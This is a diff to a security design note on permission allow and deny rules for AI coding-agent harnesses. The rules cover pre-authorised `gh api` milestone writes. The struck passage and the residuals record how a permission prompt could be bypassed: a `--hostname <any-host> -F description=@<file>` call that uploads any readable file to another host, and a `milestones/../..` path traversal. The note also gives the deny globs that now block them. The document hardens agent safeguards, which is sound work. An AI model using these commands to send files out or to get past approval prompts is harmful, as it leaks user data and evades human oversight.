@@ -153,17 +153,32 @@ Measured where a harness offers an instrument; modelled otherwise, and said whic
   Claude Code 2.1.331), a ref force-update and an Actions secret write, acts the floor denies by name
   through other commands. The Kiro V3 match list had the same width; the Kiro CLI 2.x pattern matched the
   shape `<name>/<name>`, any pair.)*
-- **The allow is pinned to the overlay's repositories.** Each rule starts with the literal path
+- ~~**The allow is pinned to the overlay's repositories.** Each rule starts with the literal path
   `gh api repos/<owner>/<repo>/milestones` (Claude Code, Kiro V3) or anchors it (Kiro CLI 2.x, the names
   escaped), so a write to another endpoint matches only when its own path begins with that milestones
-  path; a `/milestones` in a field value, a repository DELETE, a ref update and a secret write are asked.
-  The test's table holds each of those rows. **Residuals:** a path traversal under a named repository
-  (`gh api repos/<owner>/<repo>/milestones/../..`, then another endpoint) starts with the allowed text;
-  whether `gh` or the forge resolves it to another endpoint is **not measured**. A case variant of the
-  owner or repository name matches no rule and is asked. Anything after the path is unconstrained on
-  Claude Code and Kiro V3 (the Kiro CLI 2.x pattern refuses only shell metacharacters), so `-F description=@<file>` publishes any readable local file into a milestone
-  of those repositories without a prompt. Claude Code and Kiro are modelled here, not measured in a
-  session.
+  path; a `/milestones` in a field value, a repository DELETE, a ref update and a secret write are asked.~~
+  *(Struck 2026-12-05, PR #618, agents-lead lens at `f109419`: the pin bounds the path's start and
+  nothing after it. Measured on Claude Code 2.1.337 against the pinned allow alone:
+  `gh api repos/tedeuxx/mhw/milestones --hostname <any-host> -F description=@<file>` ran with no prompt,
+  so any readable file could go to a third-party host; a `milestones/../..` traversal was allowed by the
+  permission layer too.)*
+- **The allow is pinned to the overlay's repositories, and bounded.** Each rule starts with the literal
+  path `gh api repos/<owner>/<repo>/milestones` (Claude Code, Kiro V3) or anchors it (Kiro CLI 2.x, the
+  names escaped): a `/milestones` in a field value, a repository DELETE, a ref update and a secret write
+  are asked. Beside the allow, and only where one is rendered, two Claude Code denies bound what follows
+  the path: `Bash(gh api *--hostname*)` (another host, which would receive the request and any
+  `-F @<file>` body) and `Bash(gh api *..*)` (a path traversal, in the endpoint or a field). They apply to
+  every `gh api` call, and a deny beats an allow. The lens measured both holding on Claude Code 2.1.337
+  while the skills' spelling (`gh api repos/tedeuxx/mhw/milestones -X GET -f state=all -f per_page=1 --jq length`)
+  still ran; here they are modelled. The Kiro CLI 2.x tail admits no `..` and no token starting `--h`
+  (so neither `--help` nor `--header`, which the skills do not use); the Kiro V3 rule carries the same two
+  globs in its `exclude` list (modelled, as the rest of the V3 form). The test's table holds each row.
+  **Residuals:** a traversal reaching another endpoint was **measured once, read-only: a GET of
+  `repos/tedeuxx/mhw/milestones/../..` on api.github.com returned 404**; it is now denied anyway. A
+  case variant of the owner or repository name matches no rule and is asked. A host set outside the
+  command (the `GH_HOST` environment variable or `gh`'s own configuration) is not seen by any rule.
+  Within the two repositories, `-F description=@<file>` still publishes any readable local file into a
+  milestone without a prompt. Codex has no allow, so none of this applies there.
 - **A milestone write spelled method first is denied** in Claude Code (the deny beats the allow) and
   forbidden in Codex. The skills spell the endpoint first; the test names the denied spelling.
 - **Asked is not a person.** Under Claude Code's auto mode a command no rule decides goes to the
@@ -187,8 +202,9 @@ Measured where a harness offers an instrument; modelled otherwise, and said whic
   any endpoint goes from denied (by the owner's broad rule) to asked; a write through `-f` with no method
   flag was never caught and still is not; Codex has no pre-authorised milestone act; ~~the Claude Code
   and Kiro V3 allow admit a crafted write whose text carries `/milestones`;~~ the allow is pinned to the
-  overlay's repositories, so a machine without that file pre-authorises no milestone call, and a traversal
-  under a named repository is not measured; the narrow tier, read-only
+  overlay's repositories and bounded against another host and a traversal, so a machine without that file
+  pre-authorises no milestone call, and the two bounding denies also refuse every other `gh api` call
+  that carries `--hostname` or `..`; the narrow tier, read-only
   until now, pre-authorises one write family, the milestones.
 
 ## Links
